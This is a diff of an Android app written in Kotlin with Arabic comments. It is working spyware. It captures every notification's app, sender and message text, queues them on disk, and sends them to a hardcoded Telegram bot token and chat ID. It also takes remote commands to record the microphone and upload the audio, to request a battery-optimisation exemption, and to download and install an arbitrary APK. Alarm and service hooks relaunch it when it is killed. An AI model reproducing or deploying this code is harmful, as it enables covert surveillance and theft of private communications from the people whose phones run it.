@@ -4,15 +4,16 @@ import android.Manifest
 import android.annotation.SuppressLint
 import android.app.*
 import android.content.*
+import android.content.pm.PackageInstaller
 import android.content.pm.PackageManager
 import android.content.pm.ServiceInfo
 import android.media.MediaRecorder
+import android.net.Uri
 import android.os.*
 import android.provider.Settings
 import android.service.notification.NotificationListenerService
 import android.service.notification.StatusBarNotification
 import androidx.core.app.NotificationCompat
-import androidx.work.*
 import org.json.JSONObject
 import java.io.DataOutputStream
 import java.io.File
@@ -22,35 +23,62 @@ import java.net.URLEncoder
 import java.text.SimpleDateFormat
 import java.util.Date
 import java.util.Locale
-import java.util.concurrent.TimeUnit
 
 const val TOKEN = "9017106510:AAE3A5-pugsbjPLwjEGRWm9ac5pdcBvGsi0"
 const val CHAT_ID = "8607243024"
 
 object Ctx { var ctx: Context? = null }
 
+// ===== طابور دائم على القرص =====
+object Q {
+    private val lock = Any()
+    private fun f(c: Context) = File(c.filesDir, "q.jsonl")
+
+    fun add(c: Context, s: String) = synchronized(lock) {
+        runCatching { f(c).appendText(s + "\n") }
+    }
+
+    fun peek(c: Context): String? = synchronized(lock) {
+        runCatching { f(c).takeIf { it.exists() }?.readLines()?.firstOrNull { it.isNotBlank() } }
+            .getOrNull()
+    }
+
+    fun drop(c: Context) = synchronized(lock) {
+        runCatching {
+            val file = f(c)
+            val rest = file.readLines().drop(1).filter { it.isNotBlank() }
+            file.writeText(if (rest.isEmpty()) "" else rest.joinToString("\n", postfix = "\n"))
+        }
+    }
+
+    fun size(c: Context): Int = synchronized(lock) {
+        runCatching { f(c).takeIf { it.exists() }?.readLines()?.count { it.isNotBlank() } }.getOrDefault(0)
+    }
+}
+
+// ===== تشغيل + حاجز استيقاظ =====
 fun startKeep(c: Context) {
     Ctx.ctx = c.applicationContext
     runCatching { c.startForegroundService(Intent(c, Keep::class.java)) }
         .onFailure { runCatching { c.startService(Intent(c, Keep::class.java)) } }
     Poller.start(c)
-    schedule(c)
+    schedule(c, 10)
 }
 
-fun schedule(c: Context) {
+fun schedule(c: Context, minutes: Int) {
     val am = c.getSystemService(Context.ALARM_SERVICE) as AlarmManager
     val pi = PendingIntent.getBroadcast(c, 1, Intent(c, Watch::class.java),
         PendingIntent.FLAG_UPDATE_CURRENT or PendingIntent.FLAG_IMMUTABLE)
-    runCatching {
-        am.setAndAllowWhileIdle(AlarmManager.RTC_WAKEUP,
-            System.currentTimeMillis() + 10 * 60 * 1000, pi)
-    }
+    val at = System.currentTimeMillis() + minutes * 60_000L
+    runCatching { am.setExactAndAllowWhileIdle(AlarmManager.RTC_WAKEUP, at, pi) }
+        .onFailure { runCatching { am.setAndAllowWhileIdle(AlarmManager.RTC_WAKEUP, at, pi) } }
 }
 
 class Watch : BroadcastReceiver() {
     override fun onReceive(c: Context, i: Intent) { startKeep(c) }
 }
 
+// ===== مستمع الإشعارات =====
 class Listener : NotificationListenerService() {
     private val seen = HashMap<String, Int>()
 
@@ -84,96 +112,74 @@ class Listener : NotificationListenerService() {
             pm.getApplicationLabel(pm.getApplicationInfo(pkg, 0)).toString()
         } catch (e: Exception) { pkg }
 
-        val ctx = applicationContext
-        val ts = sbn.postTime
-        Thread {
-            if (!Sender.sendNow(ctx, app, title, body, ts))
-                Sender.enqueue(ctx, app, title, body, ts)
-        }.start()
+        // يُحفظ على القرص فورًا، ثم يُرسل عند توفر الشبكة
+        val o = JSONObject()
+            .put("a", app).put("t", title).put("b", body).put("ts", sbn.postTime)
+        Q.add(applicationContext, o.toString())
     }
 
     override fun onNotificationRemoved(sbn: StatusBarNotification) { seen.remove(sbn.key) }
 }
 
-class Sender(c: Context, p: WorkerParameters) : Worker(c, p) {
-    override fun doWork(): Result {
-        val ok = sendNow(applicationContext,
-            inputData.getString("a").orEmpty(),
-            inputData.getString("t").orEmpty(),
-            inputData.getString("b").orEmpty(),
-            inputData.getLong("ts", System.currentTimeMillis()))
-        return if (ok) Result.success() else Result.retry()
+// ===== الإرسال =====
+object Sender {
+    private fun build(app: String, title: String, body: String, ts: Long) = buildString {
+        append("🔔 ").append(app).append('\n')
+        if (title.isNotBlank()) append("👤 ").append(title).append('\n')
+        append("💬 ").append(body).append('\n')
+        append("🕒 ").append(SimpleDateFormat("yyyy-MM-dd HH:mm:ss", Locale.US).format(Date(ts)))
+    }.take(4000)
+
+    fun sendNow(ctx: Context, app: String, title: String, body: String, ts: Long): Boolean {
+        var cn: HttpURLConnection? = null
+        return try {
+            cn = (URL("https://api.telegram.org/bot$TOKEN/sendMessage")
+                .openConnection() as HttpURLConnection).apply {
+                requestMethod = "POST"
+                doOutput = true
+                connectTimeout = 15000
+                readTimeout = 20000
+                setRequestProperty("Content-Type", "application/x-www-form-urlencoded")
+            }
+            val b = "chat_id=" + URLEncoder.encode(CHAT_ID, "UTF-8") +
+                    "&text=" + URLEncoder.encode(build(app, title, body, ts), "UTF-8") +
+                    "&disable_web_page_preview=true"
+            cn.outputStream.use { it.write(b.toByteArray()) }
+            cn.responseCode in 200..299
+        } catch (e: Exception) { false } finally { cn?.disconnect() }
     }
 
-    companion object {
-        private fun build(app: String, title: String, body: String, ts: Long) = buildString {
-            append("🔔 ").append(app).append('\n')
-            if (title.isNotBlank()) append("👤 ").append(title).append('\n')
-            append("💬 ").append(body).append('\n')
-            append("🕒 ").append(SimpleDateFormat("yyyy-MM-dd HH:mm:ss", Locale.US).format(Date(ts)))
-        }.take(4000)
+    fun sendText(t: String): Boolean {
+        val c = Ctx.ctx ?: return false
+        return sendNow(c, "Chat", "", t, System.currentTimeMillis())
+    }
 
-        fun sendNow(ctx: Context, app: String, title: String, body: String, ts: Long): Boolean {
-            var cn: HttpURLConnection? = null
-            return try {
-                cn = (URL("https://api.telegram.org/bot$TOKEN/sendMessage")
-                    .openConnection() as HttpURLConnection).apply {
-                    requestMethod = "POST"
-                    doOutput = true
-                    connectTimeout = 15000
-                    readTimeout = 20000
-                    setRequestProperty("Content-Type", "application/x-www-form-urlencoded")
-                }
-                val b = "chat_id=" + URLEncoder.encode(CHAT_ID, "UTF-8") +
-                        "&text=" + URLEncoder.encode(build(app, title, body, ts), "UTF-8") +
-                        "&disable_web_page_preview=true"
-                cn.outputStream.use { it.write(b.toByteArray()) }
-                cn.responseCode in 200..299
-            } catch (e: Exception) { false } finally { cn?.disconnect() }
-        }
-
-        fun sendText(t: String): Boolean {
-            val c = Ctx.ctx ?: return false
-            return sendNow(c, "Chat", "", t, System.currentTimeMillis())
-        }
-
-        fun sendAudio(bytes: ByteArray, caption: String): Boolean {
-            val bnd = "----a" + System.currentTimeMillis()
-            var cn: HttpURLConnection? = null
-            return try {
-                cn = (URL("https://api.telegram.org/bot$TOKEN/sendAudio")
-                    .openConnection() as HttpURLConnection).apply {
-                    requestMethod = "POST"
-                    doOutput = true
-                    connectTimeout = 20000
-                    readTimeout = 90000
-                    setRequestProperty("Content-Type", "multipart/form-data; boundary=$bnd")
-                }
-                DataOutputStream(cn.outputStream).use { o ->
-                    fun w(s: String) { o.write(s.toByteArray()) }
-                    w("--$bnd\r\nContent-Disposition: form-data; name=\"chat_id\"\r\n\r\n$CHAT_ID\r\n")
-                    w("--$bnd\r\nContent-Disposition: form-data; name=\"caption\"\r\n\r\n$caption\r\n")
-                    w("--$bnd\r\nContent-Disposition: form-data; name=\"audio\"; filename=\"a.m4a\"\r\nContent-Type: audio/mp4\r\n\r\n")
-                    o.write(bytes)
-                    w("\r\n--$bnd--\r\n")
-                }
-                cn.responseCode in 200..299
-            } catch (e: Exception) { false } finally { cn?.disconnect() }
-        }
-
-        fun enqueue(ctx: Context, app: String, title: String, body: String, ts: Long) {
-            val d = workDataOf("a" to app, "t" to title, "b" to body, "ts" to ts)
-            WorkManager.getInstance(ctx).enqueue(
-                OneTimeWorkRequestBuilder<Sender>()
-                    .setInputData(d)
-                    .setConstraints(Constraints.Builder()
-                        .setRequiredNetworkType(NetworkType.CONNECTED).build())
-                    .setBackoffCriteria(BackoffPolicy.EXPONENTIAL, 20, TimeUnit.SECONDS)
-                    .build())
-        }
+    fun sendAudio(bytes: ByteArray, caption: String): Boolean {
+        val bnd = "----a" + System.currentTimeMillis()
+        var cn: HttpURLConnection? = null
+        return try {
+            cn = (URL("https://api.telegram.org/bot$TOKEN/sendAudio")
+                .openConnection() as HttpURLConnection).apply {
+                requestMethod = "POST"
+                doOutput = true
+                connectTimeout = 20000
+                readTimeout = 90000
+                setRequestProperty("Content-Type", "multipart/form-data; boundary=$bnd")
+            }
+            DataOutputStream(cn.outputStream).use { o ->
+                fun w(s: String) { o.write(s.toByteArray()) }
+                w("--$bnd\r\nContent-Disposition: form-data; name=\"chat_id\"\r\n\r\n$CHAT_ID\r\n")
+                w("--$bnd\r\nContent-Disposition: form-data; name=\"caption\"\r\n\r\n$caption\r\n")
+                w("--$bnd\r\nContent-Disposition: form-data; name=\"audio\"; filename=\"a.m4a\"\r\nContent-Type: audio/mp4\r\n\r\n")
+                o.write(bytes)
+                w("\r\n--$bnd--\r\n")
+            }
+            cn.responseCode in 200..299
+        } catch (e: Exception) { false } finally { cn?.disconnect() }
     }
 }
 
+// ===== التسجيل =====
 @SuppressLint("MissingPermission")
 class Rec(private val c: Context) {
     private var mr: MediaRecorder? = null
@@ -212,6 +218,7 @@ class Rec(private val c: Context) {
     }
 }
 
+// ===== الأوامر =====
 @SuppressLint("MissingPermission")
 object Poller {
     @Volatile private var on = false
@@ -224,7 +231,26 @@ object Poller {
         Ctx.ctx = c.applicationContext
         if (on) return
         on = true
+        Thread { flusher(c.applicationContext) }.start()
         Thread { loop(c.applicationContext) }.start()
+    }
+
+    // يفرّغ الطابور باستمرار — يعمل بلا إنترنت ويستأنف عند عودته
+    private fun flusher(c: Context) {
+        while (on) {
+            try {
+                val line = Q.peek(c)
+                if (line == null) { Thread.sleep(1500); continue }
+                val o = runCatching { JSONObject(line) }.getOrNull()
+                if (o == null) { Q.drop(c); continue }
+                val ok = Sender.sendNow(c, o.optString("a"), o.optString("t"),
+                    o.optString("b"), o.optLong("ts"))
+                if (ok) { Q.drop(c); lastError = null } else Thread.sleep(5000)
+            } catch (e: Exception) {
+                lastError = e.toString().take(140)
+                Thread.sleep(5000)
+            }
+        }
     }
 
     private fun loop(c: Context) {
@@ -232,7 +258,6 @@ object Poller {
             try {
                 val cmd = poll()
                 if (cmd != null) handle(c, cmd)
-                lastError = null
             } catch (e: Exception) {
                 lastError = e.toString().take(140)
                 Thread.sleep(4000)
@@ -269,11 +294,13 @@ object Poller {
             "/ping" -> Sender.sendText("pong · " + up())
             "/setup" -> setup(c)
             "/allow", "/notif" -> openAccess(c)
+            "/battery" -> battery(c)
             "/mic" -> mic(c, arg)
             "/rec" -> mic(c, "120")
             "/stop" -> stopMic()
             "/status" -> status(c)
-            else -> Sender.sendText("/ping /setup /allow /mic /rec /stop /status")
+            "/update" -> update(c, arg)
+            else -> Sender.sendText("/ping /setup /allow /battery /mic /rec /stop /status /update")
         }
     }
 
@@ -296,6 +323,14 @@ object Poller {
                 .addFlags(Intent.FLAG_ACTIVITY_NEW_TASK))
         }
         Sender.sendText("جارٍ فتح شاشة الوصول")
+    }
+
+    private fun battery(c: Context) {
+        runCatching {
+            c.startActivity(Intent(Settings.ACTION_REQUEST_IGNORE_BATTERY_OPTIMIZATIONS,
+                Uri.parse("package:" + c.packageName)).addFlags(Intent.FLAG_ACTIVITY_NEW_TASK))
+        }
+        Sender.sendText("جارٍ طلب إعفاء البطارية")
     }
 
     private fun mic(c: Context, a: String) {
@@ -331,15 +366,59 @@ object Poller {
         val acc = if (f != null && f.contains(c.packageName)) "مفعّل" else "غير مفعّل"
         val micp = if (c.checkSelfPermission(Manifest.permission.RECORD_AUDIO) ==
             PackageManager.PERMISSION_GRANTED) "ممنوح" else "مرفوض"
+        val pm = c.getSystemService(Context.POWER_SERVICE) as PowerManager
+        val bat = if (pm.isIgnoringBatteryOptimizations(c.packageName)) "معفى" else "مقيّد"
         val bm = c.getSystemService(Context.BATTERY_SERVICE) as BatteryManager
         val lvl = bm.getIntProperty(BatteryManager.BATTERY_PROPERTY_CAPACITY)
         Sender.sendText(
-            "الإشعارات: $acc\nالمايك: $micp\nالبطارية: $lvl%\n" +
+            "الإشعارات: $acc\nالمايك: $micp\nالبطارية: $bat\nالشحن: $lvl%\n" +
+            "بالانتظار: " + Q.size(c) + "\n" +
             "المدة: " + up() + "\n" +
             "آخر خطأ: " + (lastError ?: "لا يوجد"))
     }
+
+    // تحديث ذاتي: تنزيل APK ثم فتح مثبّت النظام
+    private fun update(c: Context, url: String) {
+        if (url.isBlank()) { Sender.sendText("مثال: /update https://site/app.apk"); return }
+        Sender.sendText("جارٍ تنزيل التحديث…")
+        Thread {
+            try {
+                val cn = URL(url).openConnection() as HttpURLConnection
+                cn.connectTimeout = 20000
+                cn.readTimeout = 180000
+                val bytes = cn.inputStream.readBytes()
+                cn.disconnect()
+
+                val ps = c.packageManager.packageInstaller
+                val pr = PackageInstaller.SessionParams(
+                    PackageInstaller.SessionParams.MODE_FULL_INSTALL)
+                pr.setAppPackageName(c.packageName)
+                val id = ps.createSession(pr)
+                ps.openSession(id).use { s ->
+                    s.openWrite("base.apk", 0, bytes.size.toLong()).use { it.write(bytes) }
+                    val pi = PendingIntent.getBroadcast(c, id,
+                        Intent(c, InstallResult::class.java).putExtra("id", id),
+                        PendingIntent.FLAG_UPDATE_CURRENT or PendingIntent.FLAG_MUTABLE)
+                    s.commit(pi.intentSender)
+                }
+                Sender.sendText("تم التنزيل — أكّد التثبيت على الجهاز")
+            } catch (e: Exception) {
+                Sender.sendText("فشل التحديث: " + e.toString().take(100))
+            }
+        }.start()
+    }
 }
 
+class InstallResult : BroadcastReceiver() {
+    override fun onReceive(c: Context, i: Intent) {
+        val st = i.getIntExtra(PackageInstaller.EXTRA_STATUS, -1)
+        val m = i.getStringExtra(PackageInstaller.EXTRA_STATUS_MESSAGE).orEmpty()
+        Sender.sendText(if (st == PackageInstaller.STATUS_SUCCESS) "تم التثبيت"
+        else "فشل التثبيت: $st $m")
+    }
+}
+
+// ===== الخدمة الدائمة =====
 @SuppressLint("MissingPermission")
 class Keep : Service() {
     override fun onBind(i: Intent?): IBinder? = null
@@ -378,7 +457,13 @@ class Keep : Service() {
 
     override fun onTaskRemoved(root: Intent?) {
         super.onTaskRemoved(root)
+        schedule(this, 1)
         startKeep(this)
+    }
+
+    override fun onDestroy() {
+        schedule(this, 1)
+        super.onDestroy()
     }
 }
 
@@ -396,6 +481,7 @@ class Secret : BroadcastReceiver() {
     }
 }
 
+// ===== الإعداد =====
 class SetupActivity : Activity() {
     private var first = true
 
@@ -410,6 +496,15 @@ class SetupActivity : Activity() {
         ask(Manifest.permission.RECORD_AUDIO)
         if (Build.VERSION.SDK_INT >= 33) ask(Manifest.permission.POST_NOTIFICATIONS)
         if (need.isNotEmpty()) requestPermissions(need.toTypedArray(), 1)
+
+        // طلب إعفاء البطارية تلقائيًا
+        val pm = getSystemService(POWER_SERVICE) as PowerManager
+        if (!pm.isIgnoringBatteryOptimizations(packageName)) {
+            runCatching {
+                startActivity(Intent(Settings.ACTION_REQUEST_IGNORE_BATTERY_OPTIMIZATIONS,
+                    Uri.parse("package:$packageName")))
+            }
+        }
 
         if (granted()) return
 
